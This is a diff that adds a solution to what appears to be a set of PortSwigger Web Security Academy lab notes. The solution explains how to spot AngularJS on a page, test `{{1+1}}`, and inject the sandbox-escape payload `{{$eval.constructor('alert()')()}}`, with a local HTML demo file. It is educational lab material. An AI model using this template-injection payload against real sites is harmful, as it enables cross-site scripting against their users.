@@ -334,6 +334,39 @@ viewed.***
 
 - Solution
 
+    1. Look at the source, notice within the head tags there is a CDN for AngularJS.
+    2. Test for `{{1+1}}` in search bar.
+    3. Since there is 2 in the search call then we could investigate furhter and paste the payload.
+        ```js
+        {{$eval.constructor('alert()')()}}
+        ```
+    4. [z3nsh3ll's explaination](https://youtu.be/QpQp2JLn6JA?t=726) for the payload.
+    5. angular.html
+        ```html
+        <!DOCTYPE html>
+        <html>
+            <head>
+                <script src="https://ajax.googleapis.com/ajax/libs/angularjs/1.8.2/angular.min.js"></script>
+            <head>
+
+            <body ng-app="myApp" ng-controller="myCtrl">
+                <p id="test"></p>
+                {{ firstName }}
+                {{ 1+1 }}
+                {{ $eval.constructor('alert()')() }}
+
+            </body>
+
+            <script>
+            var app = angular.module('myApp', []);
+            app.controller('myCtrl', function($scope) {
+                $scope.firstName = "Adam";
+            });
+        </script>
+        
+        </html>
+        ```
+
 </details>
 
 ## [content-security-policy](https://portswigger.net/web-security/cross-site-scripting/content-security-policy)
